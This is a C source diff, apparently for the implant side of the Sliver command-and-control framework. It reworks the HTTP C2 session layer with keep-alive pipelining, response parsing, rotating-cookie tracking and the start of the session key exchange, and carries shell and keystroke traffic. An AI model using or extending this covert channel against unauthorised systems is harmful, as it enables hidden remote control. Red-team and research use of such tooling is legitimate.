@@ -5,17 +5,27 @@
  * session's CipherContext. This module implements that conversation; the
  * primitives come from H1/H2.
  *
- *   establish: HTTPSSessionInit{Key} -> age key exchange -> POST -> 200
+ *   establish: HTTPSessionInit{Key} -> age key exchange -> POST -> 200
  *              -> remember Set-Cookie (name is random per response, see
  *                 server/c2/http.go getCookieName)
  *   send     : POST encode(cipher(envelope))      -> 202 Accepted
  *   recv     : GET  (cookie) -> 200 verify(sig) + decode(cipher(body)) | 204 idle
  *                                                                    | 403 stale
- *   close    : drop the cookie
+ *   close    : flush the send queue, drop both connections and the cookie
  *
  * The request nonce carries the selected codec (EncoderFromNonce: id = nonce %
  * 65537), so no in-band negotiation is needed: both sides derive it from the
  * same id in the injected configuration.
+ *
+ * Wire directions are NOT symmetric (see docs/refactor/23-http-c2-protocol.md §2):
+ *   upstream   : bare nonce||AEAD, the server decrypts from byte 0 (no signature);
+ *   downstream : [74B minisign raw signature][nonce||AEAD], verified here.
+ *
+ * Latency: one POST carries exactly one envelope (the server unmarshals the whole
+ * plaintext into a single Envelope), so batching happens at the HTTP layer instead:
+ * both directions keep their connection alive, and envelopes that arrive within
+ * SLIVER_HTTP_SESSION_FLUSH_WINDOW_MS are written back to back before the
+ * responses are drained (request pipelining), turning N round trips into one.
  */
 #include "sliver/http_session.h"
 
@@ -32,6 +42,11 @@
 #include "sliver/transport.h"
 
 #define HTTP_SESSION_RECV_TIMEOUT_MS 15000
+/* Send coalescing: flush when this many requests are queued, or when the oldest
+ * one has waited this long. A lone keystroke frame costs at most the window, a
+ * burst of shell output collapses into one write + one drain. */
+#define HTTP_SESSION_FLUSH_MAX_FRAMES 8
+#define HTTP_SESSION_FLUSH_WINDOW_MS 5
 
 /* Encoder used for every request/response of a session.
  *
@@ -47,6 +62,8 @@
 #define SLIVER_HTTP_SESSION_ENCODER -1
 #endif
 #define HTTP_SESSION_MAX_RESPONSE (8u * 1024u * 1024u)
+#define HTTP_SESSION_MAX_PENDING (4u * 1024u * 1024u)
+#define HTTP_SESSION_CONN_BUF 8192u
 
 /* Resolves the codec for a new session (see the macro comment above). */
 static sliver_encoder_kind_t session_pick_encoder(void) {
@@ -73,30 +90,476 @@ static sliver_encoder_kind_t session_pick_encoder(void) {
 #endif
 }
 
-int sliver_http_session_init(sliver_http_session_t *s, const char *host, uint16_t port,
-                             int use_tls, const char *base_path) {
-  if (s == NULL || host == NULL) {
+/* --- one keep-alive connection ------------------------------------------- */
+typedef struct {
+  sliver_socket_t *sock;
+  sliver_tls_t *tls;
+  /* Read-ahead buffer: with keep-alive one read can span several responses, so
+   * leftovers belong to this connection, not to the caller. */
+  unsigned char buf[HTTP_SESSION_CONN_BUF];
+  size_t have;
+  size_t off;
+  int poll; /* 1 = the long-poll connection (its timeout is the poll timeout) */
+} session_conn_t;
+
+static void conn_destroy(session_conn_t *c) {
+  if (c == NULL) {
+    return;
+  }
+  if (c->tls != NULL) {
+    sliver_tls_close(c->tls);
+  }
+  if (c->sock != NULL) {
+    sliver_socket_close(c->sock);
+  }
+  c->tls = NULL;
+  c->sock = NULL;
+  c->have = 0;
+  c->off = 0;
+}
+
+static void conn_release(void **slot) {
+  session_conn_t *c = (session_conn_t *)*slot;
+  if (c == NULL) {
+    return;
+  }
+  conn_destroy(c);
+  free(c);
+  *slot = NULL;
+}
+
+static int conn_open(sliver_http_session_t *s, int poll, void **slot) {
+  session_conn_t *c;
+  int timeout_ms = HTTP_SESSION_RECV_TIMEOUT_MS;
+
+  if (*slot != NULL) {
+    return 0;
+  }
+  c = (session_conn_t *)calloc(1, sizeof(*c));
+  if (c == NULL) {
     return -1;
   }
-  memset(s, 0, sizeof(*s));
-  (void)snprintf(s->host, sizeof(s->host), "%s", host);
-  s->port = port;
-  s->use_tls = use_tls;
-  (void)snprintf(s->base_path, sizeof(s->base_path), "%s",
-                 base_path != NULL && base_path[0] != '\0' ? base_path : "/");
-  s->enc = session_pick_encoder();
-  LOG_DEBUG("http-c2: session encoder %s", sliver_encoder_kind_name(s->enc));
-  s->poll_timeout_ns = sliver_config_poll_timeout_ns();
-  if (s->poll_timeout_ns <= 0) {
-    /* Default so an idle poll does not spin: the listener answers 204 at once
-     * when it has nothing queued, and without a non-zero timeout the session
-     * loop would issue thousands of requests per minute. */
-    s->poll_timeout_ns = 5000000000LL;
+  c->poll = poll;
+  if (poll && s->poll_timeout_ns > 0) {
+    long long ms = s->poll_timeout_ns / 1000000LL;
+    if (ms > 0 && ms < 120000) {
+      timeout_ms = (int)ms;
+    }
+  }
+  s->timeout_ms = timeout_ms;
+  if (s->use_tls) {
+    char errbuf[256];
+    errbuf[0] = '\0';
+    if (sliver_tls_connect_plain(&c->tls, s->host, s->port, errbuf, sizeof(errbuf)) != 0) {
+      LOG_WARN("http-c2: tls connect failed: %s", errbuf);
+      free(c);
+      return -1;
+    }
+  } else {
+    c->sock = sliver_tcp_connect(s->host, s->port);
+    if (c->sock == NULL) {
+      LOG_WARN("http-c2: cannot connect to %s:%u", s->host, (unsigned)s->port);
+      free(c);
+      return -1;
+    }
+    sliver_socket_set_recv_timeout(c->sock, timeout_ms);
+    sliver_socket_set_send_timeout(c->sock, HTTP_SESSION_RECV_TIMEOUT_MS);
+  }
+  *slot = c;
+  return 0;
+}
+
+static long conn_raw_read(session_conn_t *c, void *dst, size_t len) {
+  if (c->tls != NULL) {
+    return sliver_tls_read(c->tls, dst, len);
+  }
+  return sliver_socket_recv(c->sock, dst, len);
+}
+
+static int conn_write_all(session_conn_t *c, const void *buf, size_t len) {
+  const unsigned char *p = (const unsigned char *)buf;
+  size_t sent = 0;
+  while (sent < len) {
+    long n = c->tls != NULL ? sliver_tls_write(c->tls, p + sent, len - sent)
+                            : sliver_socket_send(c->sock, p + sent, len - sent);
+    if (n <= 0) {
+      return -1;
+    }
+    sent += (size_t)n;
   }
   return 0;
 }
 
-/* --- minimal HTTP exchange ---------------------------------------------- */
+/* Pulls more bytes into the connection buffer (compacting the leftovers first). */
+static int conn_fill(session_conn_t *c) {
+  long n;
+  if (c->off > 0) {
+    if (c->have > c->off) {
+      memmove(c->buf, c->buf + c->off, c->have - c->off);
+    }
+    c->have -= c->off;
+    c->off = 0;
+  }
+  if (c->have >= sizeof(c->buf)) {
+    return -1; /* headers longer than the read-ahead buffer */
+  }
+  n = conn_raw_read(c, c->buf + c->have, sizeof(c->buf) - c->have);
+  if (n <= 0) {
+    return -1;
+  }
+  c->have += (size_t)n;
+  return 0;
+}
+
+static int conn_read_exact(session_conn_t *c, unsigned char *dst, size_t len) {
+  size_t got = 0;
+  while (got < len) {
+    size_t avail = c->have - c->off;
+    if (avail == 0) {
+      if (conn_fill(c) != 0) {
+        return -1;
+      }
+      avail = c->have - c->off;
+    }
+    {
+      size_t take = avail < (len - got) ? avail : (len - got);
+      memcpy(dst + got, c->buf + c->off, take);
+      c->off += take;
+      got += take;
+    }
+  }
+  return 0;
+}
+
+static int conn_read_line(session_conn_t *c, char *line, size_t cap) {
+  size_t used = 0;
+  for (;;) {
+    size_t avail = c->have - c->off;
+    if (avail == 0) {
+      if (conn_fill(c) != 0) {
+        return -1;
+      }
+      continue;
+    }
+    {
+      unsigned char ch = c->buf[c->off++];
+      if (ch == '\n') {
+        if (used > 0 && line[used - 1] == '\r') {
+          used--;
+        }
+        line[used] = '\0';
+        return 0;
+      }
+      if (used + 1 >= cap) {
+        return -1;
+      }
+      line[used++] = (char)ch;
+    }
+  }
+}
+
+static int conn_read_to_eof(session_conn_t *c, unsigned char **body, size_t *body_len) {
+  size_t cap = 4096;
+  size_t len = 0;
+  unsigned char *buf = (unsigned char *)malloc(cap);
+  if (buf == NULL) {
+    return -1;
+  }
+  for (;;) {
+    size_t avail = c->have - c->off;
+    if (avail == 0) {
+      if (conn_fill(c) != 0) {
+        break;
+      }
+      avail = c->have - c->off;
+    }
+    if (len + avail > HTTP_SESSION_MAX_RESPONSE) {
+      free(buf);
+      return -1;
+    }
+    if (len + avail > cap) {
+      size_t want = cap;
+      unsigned char *grown;
+      while (want < len + avail) {
+        want *= 2;
+      }
+      grown = (unsigned char *)realloc(buf, want);
+      if (grown == NULL) {
+        free(buf);
+        return -1;
+      }
+      buf = grown;
+      cap = want;
+    }
+    memcpy(buf + len, c->buf + c->off, avail);
+    len += avail;
+    c->off += avail;
+  }
+  *body = buf;
+  *body_len = len;
+  return 0;
+}
+
+/* Case-insensitive "does this header block contain `name` as a field"? */
+static const char *header_find(const char *hdrs, size_t len, const char *name) {
+  size_t name_len = strlen(name);
+  size_t i;
+  for (i = 0; i + name_len < len; ++i) {
+    size_t j;
+    if (i != 0 && hdrs[i - 1] != '\n') {
+      continue;
+    }
+    for (j = 0; j < name_len; ++j) {
+      char a = hdrs[i + j];
+      if (a >= 'A' && a <= 'Z') {
+        a = (char)(a - 'A' + 'a');
+      }
+      if (a != name[j]) {
+        break;
+      }
+    }
+    if (j == name_len && hdrs[i + name_len] == ':') {
+      return hdrs + i + name_len + 1;
+    }
+  }
+  return NULL;
+}
+
+static int header_contains(const char *hdrs, size_t len, const char *name,
+                           const char *needle) {
+  const char *v = header_find(hdrs, len, name);
+  size_t limit;
+  size_t needle_len = strlen(needle);
+  size_t i;
+  if (v == NULL) {
+    return 0;
+  }
+  limit = (size_t)(hdrs + len - v);
+  for (i = 0; i + needle_len <= limit; ++i) {
+    size_t j;
+    for (j = 0; j < needle_len; ++j) {
+      char a = v[i + j];
+      if (a >= 'A' && a <= 'Z') {
+        a = (char)(a - 'A' + 'a');
+      }
+      if (a != needle[j]) {
+        break;
+      }
+    }
+    if (j == needle_len) {
+      return 1;
+    }
+  }
+  return 0;
+}
+
+static int header_number(const char *hdrs, size_t len, const char *name,
+                         unsigned long long *out) {
+  const char *v = header_find(hdrs, len, name);
+  unsigned long long n = 0;
+  int digits = 0;
+  if (v == NULL) {
+    return -1;
+  }
+  while (*v == ' ' || *v == '\t') {
+    v++;
+  }
+  while (*v >= '0' && *v <= '9') {
+    n = n * 10 + (unsigned long long)(*v - '0');
+    v++;
+    digits++;
+  }
+  if (digits == 0) {
+    return -1;
+  }
+  *out = n;
+  return 0;
+}
+
+/* Reads one response. *keep_alive is cleared when the connection cannot be
+ * reused (server said close, or the body was delimited by EOF). The session is
+ * updated with any rotated Set-Cookie, which is why it is passed in. */
+static void session_absorb_cookie(sliver_http_session_t *s, const char *hdr_block,
+                                  size_t len);
+
+static int conn_read_response(sliver_http_session_t *s, session_conn_t *c, int *status,
+                              unsigned char **body, size_t *body_len, int *keep_alive) {
+  size_t hdr_len = 0;
+  size_t scan;
+  const char *status_line;
+  int found = 0;
+
+  if (body != NULL) {
+    *body = NULL;
+  }
+  if (body_len != NULL) {
+    *body_len = 0;
+  }
+  *keep_alive = 1;
+
+  /* Locate the end of the header block. */
+  for (;;) {
+    size_t avail = c->have - c->off;
+    for (scan = 0; scan + 3 < avail; ++scan) {
+      const unsigned char *p = c->buf + c->off + scan;
+      if (p[0] == '\r' && p[1] == '\n' && p[2] == '\r' && p[3] == '\n') {
+        hdr_len = scan + 4;
+        found = 1;
+        break;
+      }
+    }
+    if (found) {
+      break;
+    }
+    if (conn_fill(c) != 0) {
+      return -1; /* EOF or timeout before the headers arrived */
+    }
+  }
+
+  status_line = (const char *)(c->buf + c->off);
+  if (hdr_len < 12 || memcmp(status_line, "HTTP/1.", 7) != 0) {
+    return -1;
+  }
+  *status = (status_line[9] - '0') * 100 + (status_line[10] - '0') * 10 +
+            (status_line[11] - '0');
+
+  {
+    const char *hdrs = status_line;
+    size_t hdr_block = hdr_len;
+    unsigned long long clen = 0;
+    int has_len = header_number(hdrs, hdr_block, "content-length", &clen) == 0;
+    int chunked = header_contains(hdrs, hdr_block, "transfer-encoding", "chunked");
+    int wants_close = header_contains(hdrs, hdr_block, "connection", "close");
+    int no_body = (*status == 204 || *status == 304 || (*status >= 100 && *status < 200));
+
+    /* The listener rotates the cookie NAME on every response (getCookieName); the
+     * value is what identifies the session, so remember whatever arrived last.
+     * Copy the header block out first: it is a slice of the read buffer, not a
+     * NUL terminated string. */
+    {
+      char hdr_copy[1024];
+      size_t n = hdr_block < sizeof(hdr_copy) - 1 ? hdr_block : sizeof(hdr_copy) - 1;
+      memcpy(hdr_copy, status_line, n);
+      hdr_copy[n] = '\0';
+      session_absorb_cookie(s, hdr_copy, n);
+    }
+
+    if (wants_close) {
+      *keep_alive = 0;
+    }
+    c->off += hdr_len;
+
+    if (no_body) {
+      return 0;
+    }
+    if (chunked) {
+      unsigned char *buf = NULL;
+      size_t cap = 0;
+      size_t len = 0;
+      for (;;) {
+        char line[64];
+        unsigned long long chunk = 0;
+        size_t i;
+        if (conn_read_line(c, line, sizeof(line)) != 0) {
+          free(buf);
+          return -1;
+        }
+        for (i = 0; line[i] != '\0'; ++i) {
+          int v;
+          char ch = line[i];
+          if (ch >= '0' && ch <= '9') {
+            v = ch - '0';
+          } else if (ch >= 'a' && ch <= 'f') {
+            v = ch - 'a' + 10;
+          } else if (ch >= 'A' && ch <= 'F') {
+            v = ch - 'A' + 10;
+          } else {
+            break;
+          }
+          chunk = chunk * 16 + (unsigned long long)v;
+        }
+        if (chunk == 0) {
+          (void)conn_read_line(c, line, sizeof(line)); /* trailing CRLF */
+          break;
+        }
+        if (len + (size_t)chunk > HTTP_SESSION_MAX_RESPONSE) {
+          free(buf);
+          return -1;
+        }
+        if (len + (size_t)chunk > cap) {
+          size_t want = cap == 0 ? 4096 : cap;
+          unsigned char *grown;
+          while (want < len + (size_t)chunk) {
+            want *= 2;
+          }
+          grown = (unsigned char *)realloc(buf, want);
+          if (grown == NULL) {
+            free(buf);
+            return -1;
+          }
+          buf = grown;
+          cap = want;
+        }
+        if (conn_read_exact(c, buf + len, (size_t)chunk) != 0) {
+          free(buf);
+          return -1;
+        }
+        len += (size_t)chunk;
+        (void)conn_read_line(c, line, sizeof(line)); /* CRLF after the chunk */
+      }
+      if (body != NULL) {
+        *body = buf;
+        *body_len = len;
+      } else {
+        free(buf);
+      }
+      return 0;
+    }
+    if (has_len) {
+      unsigned char *buf;
+      if (clen > HTTP_SESSION_MAX_RESPONSE) {
+        return -1;
+      }
+      if (clen == 0) {
+        return 0;
+      }
+      buf = (unsigned char *)malloc((size_t)clen);
+      if (buf == NULL) {
+        return -1;
+      }
+      if (conn_read_exact(c, buf, (size_t)clen) != 0) {
+        free(buf);
+        return -1;
+      }
+      if (body != NULL) {
+        *body = buf;
+        *body_len = (size_t)clen;
+      } else {
+        free(buf);
+      }
+      return 0;
+    }
+  }
+
+  /* No framing headers: the body runs to EOF, so the connection is spent. */
+  *keep_alive = 0;
+  {
+    unsigned char *buf = NULL;
+    size_t len = 0;
+    if (conn_read_to_eof(c, &buf, &len) != 0) {
+      return -1;
+    }
+    if (body != NULL) {
+      *body = buf;
+      *body_len = len;
+    } else {
+      free(buf);
+    }
+  }
+  return 0;
+}
+
+/* --- request building ---------------------------------------------------- */
 /* The listener derives the encoder from a nonce carried in the URL
  * (server/c2/http.go getNoncesFromURL: query values or path segments that parse
  * as uint64). Without one it answers 404 with ErrMissingNonce. We emit a nonce
@@ -123,20 +586,99 @@ static void session_target(sliver_http_session_t *s, char *out, size_t cap) {
   (void)snprintf(out, cap, "%s%c%c=%llu", s->base_path,
                  strchr(s->base_path, '?') != NULL ? '&' : '?', key, nonce);
 }
+
+/* Builds a complete HTTP/1.1 request (head + body) so N of them can be written
+ * back to back before any response is drained. */
+static int request_build(sliver_http_session_t *s, const char *method, const void *body,
+                         size_t body_len, int keep_alive, unsigned char **out,
+                         size_t *out_len) {
+  char target[768];
+  char head[1024];
+  int head_len;
+  unsigned char *buf;
+
+  session_target(s, target, sizeof(target));
+  if (s->have_cookie) {
+    head_len = snprintf(head, sizeof(head),
+                        "%s %s HTTP/1.1\r\n"
+                        "Host: %s:%u\r\n"
+                        "Content-Type: application/octet-stream\r\n"
+                        "Content-Length: %u\r\n"
+                        "Cookie: %s=%s\r\n"
+                        "%s"
+                        "\r\n",
+                        method, target, s->host, (unsigned)s->port, (unsigned)body_len,
+                        s->cookie_name, s->cookie_value,
+                        keep_alive ? "Connection: keep-alive\r\n" : "Connection: close\r\n");
+  } else {
+    head_len = snprintf(head, sizeof(head),
+                        "%s %s HTTP/1.1\r\n"
+                        "Host: %s:%u\r\n"
+                        "Content-Type: application/octet-stream\r\n"
+                        "Content-Length: %u\r\n"
+                        "%s"
+                        "\r\n",
+                        method, target, s->host, (unsigned)s->port, (unsigned)body_len,
+                        keep_alive ? "Connection: keep-alive\r\n" : "Connection: close\r\n");
+  }
+  if (head_len <= 0 || (size_t)head_len >= sizeof(head)) {
+    return -1;
+  }
+  buf = (unsigned char *)malloc((size_t)head_len + body_len);
+  if (buf == NULL) {
+    return -1;
+  }
+  memcpy(buf, head, (size_t)head_len);
+  if (body_len != 0 && body != NULL) {
+    memcpy(buf + head_len, body, body_len);
+  }
+  *out = buf;
+  *out_len = (size_t)head_len + body_len;
+  return 0;
+}
+
+static void session_absorb_cookie(sliver_http_session_t *s, const char *hdr, size_t len) {
+  const char *cookie;
+  if (s == NULL || hdr == NULL) {
+    return;
+  }
+  cookie = strstr(hdr, "Set-Cookie: ");
+  if (cookie == NULL || (size_t)(cookie - hdr) >= len) {
+    return;
+  }
+  {
+    const char *eq = strchr(cookie, '=');
+    if (eq != NULL) {
+      size_t name_len = (size_t)(eq - (cookie + 12));
+      const char *end = strchr(eq + 1, ';');
+      size_t value_len = end != NULL ? (size_t)(end - (eq + 1)) : strlen(eq + 1);
+      if (name_len < sizeof(s->cookie_name) && value_len < sizeof(s->cookie_value)) {
+        memcpy(s->cookie_name, cookie + 12, name_len);
+        s->cookie_name[name_len] = '\0';
+        memcpy(s->cookie_value, eq + 1, value_len);
+        s->cookie_value[value_len] = '\0';
+        s->have_cookie = 1;
+        LOG_DEBUG("http-c2: session cookie %s (%u bytes)", s->cookie_name,
+                  (unsigned)value_len);
+      }
+    }
+  }
+}
+
+/* One request/response on its own throwaway connection (used for the anonymous
+ * session init, where there is no cookie and therefore nothing to reuse). */
 int sliver_http_session_exchange(sliver_http_session_t *s, const char *method,
                                  const char *path, const void *body, size_t body_len,
                                  int *status_out, unsigned char **resp_body,
                                  size_t *resp_len) {
-  sliver_socket_t *sock = NULL;
-  sliver_tls_t *tls = NULL;
-  char head[1024];
-  char target[768];
-  char errbuf[256];
-  int head_len;
-  size_t sent = 0;
-  unsigned char *buf = NULL;
-  size_t total = 0;
-  size_t cap = 0;
+  session_conn_t *conn = NULL;
+  unsigned char *request = NULL;
+  size_t request_len = 0;
+  unsigned char *resp = NULL;
+  size_t resp_size = 0;
+  int keep_alive = 0;
+  int status = 0;
+  int rc = -1;
 
   if (status_out != NULL) {
     *status_out = 0;
@@ -147,207 +689,167 @@ int sliver_http_session_exchange(sliver_http_session_t *s, const char *method,
   if (resp_len != NULL) {
     *resp_len = 0;
   }
+  (void)path; /* request_build derives the target from the session/profile */
 
-  session_target(s, target, sizeof(target));
-  {
-    /* Long poll: a GET waits up to poll_timeout; a POST must not. */
-    int timeout_ms = HTTP_SESSION_RECV_TIMEOUT_MS;
-    if (s->poll_timeout_ns > 0 && method != NULL && strcmp(method, "GET") == 0) {
-      long long ms = s->poll_timeout_ns / 1000000LL;
-      if (ms > 0 && ms < 120000) {
-        timeout_ms = (int)ms;
-      }
-    }
-    s->timeout_ms = timeout_ms;
+  if (conn_open(s, 0, (void **)&conn) != 0) {
+    return -1;
   }
-
-  if (s->use_tls) {
-    errbuf[0] = '\0';
-    if (sliver_tls_connect_plain(&tls, s->host, s->port, errbuf, sizeof(errbuf)) != 0) {
-      LOG_WARN("http-c2: tls connect failed: %s", errbuf);
-      return -1;
-    }
-  } else {
-    sock = sliver_tcp_connect(s->host, s->port);
-    if (sock == NULL) {
-      LOG_WARN("http-c2: cannot connect to %s:%u", s->host, (unsigned)s->port);
-      return -1;
-    }
-    sliver_socket_set_recv_timeout(sock, s->timeout_ms);
-    sliver_socket_set_send_timeout(sock, HTTP_SESSION_RECV_TIMEOUT_MS);
+  if (request_build(s, method != NULL ? method : "GET", body, body_len, 0, &request,
+                    &request_len) != 0) {
+    goto done;
   }
-
-  head_len = snprintf(head, sizeof(head),
-                      "%s %s HTTP/1.1\r\n"
-                      "Host: %s:%u\r\n"
-                      "Content-Type: application/octet-stream\r\n"
-                      "Content-Length: %u\r\n"
-                      "Connection: close\r\n"
-                      "%s%s%s"
-                      "\r\n",
-                      method, target, s->host, (unsigned)s->port,
-                      (unsigned)body_len, s->have_cookie ? "Cookie: " : "",
-                      s->have_cookie ? s->cookie_name : "", s->have_cookie ? "" : "");
-  if (head_len <= 0 || (size_t)head_len >= sizeof(head)) {
-    goto fail;
+  if (conn_write_all(conn, request, request_len) != 0) {
+    goto done;
   }
-  if (s->have_cookie) {
-    /* Rebuild the header with the cookie value (kept separate for clarity). */
-    head_len = snprintf(head, sizeof(head),
-                        "%s %s HTTP/1.1\r\n"
-                        "Host: %s:%u\r\n"
-                        "Content-Type: application/octet-stream\r\n"
-                        "Content-Length: %u\r\n"
-                        "Connection: close\r\n"
-                        "Cookie: %s=%s\r\n"
-                        "\r\n",
-                        method, target, s->host, (unsigned)s->port,
-                        (unsigned)body_len, s->cookie_name, s->cookie_value);
-    if (head_len <= 0 || (size_t)head_len >= sizeof(head)) {
-      goto fail;
-    }
-  }
-  while (sent < (size_t)head_len) {
-    long n = tls != NULL ? sliver_tls_write(tls, head + sent, (size_t)head_len - sent)
-                         : sliver_socket_send(sock, head + sent, (size_t)head_len - sent);
-    if (n <= 0) {
-      goto fail;
-    }
-    sent += (size_t)n;
-  }
-  sent = 0;
-  while (body_len != 0 && sent < body_len) {
-    long n = tls != NULL
-                 ? sliver_tls_write(tls, (const unsigned char *)body + sent, body_len - sent)
-                 : sliver_socket_send(sock, (const unsigned char *)body + sent,
-                                      body_len - sent);
-    if (n <= 0) {
-      goto fail;
-    }
-    sent += (size_t)n;
-  }
-
-  for (;;) {
-    long n;
-    if (total + 4096 > cap) {
-      size_t want = cap == 0 ? 8192 : cap * 2;
-      unsigned char *grown;
-      if (want > HTTP_SESSION_MAX_RESPONSE) {
-        break;
-      }
-      grown = (unsigned char *)realloc(buf, want);
-      if (grown == NULL) {
-        goto fail;
-      }
-      buf = grown;
-      cap = want;
-    }
-    n = tls != NULL ? sliver_tls_read(tls, buf + total, cap - total)
-                    : sliver_socket_recv(sock, buf + total, cap - total);
-    if (n <= 0) {
-      break;
-    }
-    total += (size_t)n;
-  }
-
-  if (tls != NULL) {
-    sliver_tls_close(tls);
-  }
-  if (sock != NULL) {
-    sliver_socket_close(sock);
-  }
-
-  if (total == 0 || buf == NULL) {
+  if (conn_read_response(s, conn, &status, &resp, &resp_size, &keep_alive) != 0) {
     /* No response at all (long-poll timeout): status 0 lets the caller treat it
      * as idle instead of a failure. */
-    free(buf);
     if (status_out != NULL) {
       *status_out = 0;
     }
+    goto done;
+  }
+  if (status_out != NULL) {
+    *status_out = status;
+  }
+  rc = 0;
+  if (resp_body != NULL) {
+    *resp_body = resp;
+    resp = NULL;
+    if (resp_len != NULL) {
+      *resp_len = resp_size;
+    }
+  }
+done:
+  free(resp);
+  free(request);
+  conn_release((void **)&conn);
+  return rc;
+}
+
+/* --- pooled request path ------------------------------------------------- */
+/* Byte length of one complete request inside a batch (head + body), or 0. */
+static size_t session_request_size(const unsigned char *p, size_t avail) {
+  size_t i;
+  for (i = 0; i + 3 < avail; ++i) {
+    if (p[i] == '\r' && p[i + 1] == '\n' && p[i + 2] == '\r' && p[i + 3] == '\n') {
+      size_t head_len = i + 4;
+      unsigned long long body_len = 0;
+      if (header_number((const char *)p, head_len, "content-length", &body_len) != 0) {
+        body_len = 0;
+      }
+      return head_len + (size_t)body_len;
+    }
+  }
+  return 0;
+}
+
+static void pending_clear(sliver_http_session_t *s) {
+  s->pending_len = 0;
+  s->pending_count = 0;
+  s->pending_since_ms = 0;
+}
+
+/* Writes every queued request in one burst, then drains their responses. */
+static int session_flush(sliver_http_session_t *s) {
+  size_t offset = 0;
+  size_t i;
+  int bad = 0;
+
+  if (s->pending_count == 0) {
     return 0;
   }
-  {
-    const unsigned char *sep = NULL;
-    size_t i;
-    size_t header_len;
-    for (i = 3; i < total; ++i) {
-      if (buf[i - 3] == '\r' && buf[i - 2] == '\n' && buf[i - 1] == '\r' && buf[i] == '\n') {
-        sep = buf + i + 1;
-        break;
-      }
+  if (!s->established) {
+    pending_clear(s);
+    return -1;
+  }
+  if (conn_open(s, 0, &s->post_conn) != 0) {
+    pending_clear(s);
+    return -1;
+  }
+  /* One write for the whole batch: the requests are already complete HTTP
+   * messages, so this is the pipelined burst. */
+  if (conn_write_all((session_conn_t *)s->post_conn, s->pending, s->pending_len) != 0) {
+    LOG_WARN("http-c2: batch write failed (%u frames)",
+             (unsigned)s->pending_count);
+    conn_release(&s->post_conn);
+    pending_clear(s);
+    return -1;
+  }
+  for (i = 0; i < s->pending_count; ++i) {
+    int status = 0;
+    int keep_alive = 1;
+    int rc;
+    size_t used = session_request_size(s->pending + offset, s->pending_len - offset);
+    if (used == 0) {
+      bad = 1;
+      break;
     }
-    if (sep == NULL) {
-      free(buf);
-      return -1;
+    offset += used; /* the request bytes are already on the wire */
+    rc = conn_read_response(s, (session_conn_t *)s->post_conn, &status, NULL, NULL,
+                            &keep_alive);
+    if (rc != 0) {
+      bad = 1;
+      break;
     }
-    header_len = (size_t)(sep - buf);
-    if (status_out != NULL && header_len >= 12 && memcmp(buf, "HTTP/1.", 7) == 0) {
-      *status_out = (buf[9] - '0') * 100 + (buf[10] - '0') * 10 + (buf[11] - '0');
+    if (status != 202 && status != 204 && status != 200) {
+      LOG_WARN("http-c2: send rejected (status %d)", status);
+      bad = 1;
     }
-    /* Always track the latest cookie: the listener rotates the NAME on every\n     * response (getCookieName picks from the profile), only the value is\n     * stable. */
-    {
-      const char *hdr = (const char *)buf;
-      const char *cookie = strstr(hdr, "Set-Cookie: ");
-      if (cookie != NULL && (size_t)(cookie - hdr) < header_len) {
-        const char *eq = strchr(cookie, '=');
-        if (eq != NULL) {
-          size_t name_len = (size_t)(eq - (cookie + 12));
-          const char *end = strchr(eq + 1, ';');
-          size_t value_len = end != NULL ? (size_t)(end - (eq + 1)) : strlen(eq + 1);
-          if (name_len < sizeof(s->cookie_name) && value_len < sizeof(s->cookie_value)) {
-            memcpy(s->cookie_name, cookie + 12, name_len);
-            s->cookie_name[name_len] = '\0';
-            memcpy(s->cookie_value, eq + 1, value_len);
-            s->cookie_value[value_len] = '\0';
-            s->have_cookie = 1;
-            LOG_DEBUG("http-c2: session cookie %s (%u bytes)", s->cookie_name,
-                      (unsigned)value_len);
-          }
-        }
-      }
-    }
-    if (resp_body != NULL) {
-      size_t body_size = total - header_len;
-      if (body_size != 0) {
-        *resp_body = (unsigned char *)malloc(body_size);
-        if (*resp_body == NULL) {
-          free(buf);
-          return -1;
-        }
-        memcpy(*resp_body, sep, body_size);
-        if (resp_len != NULL) {
-          *resp_len = body_size;
-        }
-      }
+    if (!keep_alive) {
+      conn_release(&s->post_conn);
     }
   }
-  free(buf);
+  LOG_DEBUG("http-c2: flushed %u frames (%u bytes)", (unsigned)s->pending_count,
+            (unsigned)s->pending_len);
+  pending_clear(s);
+  if (bad) {
+    conn_release(&s->post_conn);
+    return -1;
+  }
   return 0;
+}
 
-fail:
-  if (tls != NULL) {
-    sliver_tls_close(tls);
+int sliver_http_session_flush(sliver_http_session_t *s) {
+  if (s == NULL) {
+    return -1;
   }
-  if (sock != NULL) {
-    sliver_socket_close(sock);
-  }
-  free(buf);
-  return -1;
+  return session_flush(s);
 }
 
 /* --- session protocol ---------------------------------------------------- */
+int sliver_http_session_init(sliver_http_session_t *s, const char *host, uint16_t port,
+                             int use_tls, const char *base_path) {
+  if (s == NULL || host == NULL) {
+    return -1;
+  }
+  memset(s, 0, sizeof(*s));
+  (void)snprintf(s->host, sizeof(s->host), "%s", host);
+  s->port = port;
+  s->use_tls = use_tls;
+  (void)snprintf(s->base_path, sizeof(s->base_path), "%s",
+                 base_path != NULL && base_path[0] != '\0' ? base_path : "/");
+  s->enc = session_pick_encoder();
+  LOG_DEBUG("http-c2: session encoder %s", sliver_encoder_kind_name(s->enc));
+  s->poll_timeout_ns = sliver_config_poll_timeout_ns();
+  if (s->poll_timeout_ns <= 0) {
+    /* Default so an idle poll does not spin: the listener answers 204 at once
+     * when it has nothing queued, and without a non-zero timeout the session
+     * loop would issue thousands of requests per minute. */
+    s->poll_timeout_ns = 5000000000LL;
+  }
+  return 0;
+}
+
 int sliver_http_session_establish(sliver_http_session_t *s) {
   unsigned char key[SLIVER_CHACHAPOLY_KEY_LEN];
   sliver_buf_t init;
-  unsigned char *init_plain = NULL;
-  size_t init_plain_len = 0;
   unsigned char *wrapped = NULL;
   size_t wrapped_len = 0;
   unsigned char *encoded = NULL;
   size_t encoded_len = 0;
   unsigned char *resp = NULL;
   size_t resp_len = 0;
-  char path[600];
   int status = 0;
   int rc = -1;
 
@@ -362,22 +864,17 @@ int sliver_http_session_establish(sliver_http_session_t *s) {
   if (sliver_buf_put_bytes(&init, 1, key, sizeof(key)) != 0) {
     return -1;
   }
-  init_plain = (unsigned char *)init.data;
-  init_plain_len = init.len;
 
-  if (sliver_age_keyex_to_server_config(init_plain, init_plain_len, &wrapped,
-                                       &wrapped_len) != 0) {
+  if (sliver_age_keyex_to_server_config(init.data, init.len, &wrapped, &wrapped_len) != 0) {
     LOG_WARN("http-c2: age key exchange failed (are the age secrets injected?)");
     goto done;
   }
-  if (sliver_encoder_encode(s->enc, wrapped, wrapped_len, &encoded,
-                            &encoded_len) != 0) {
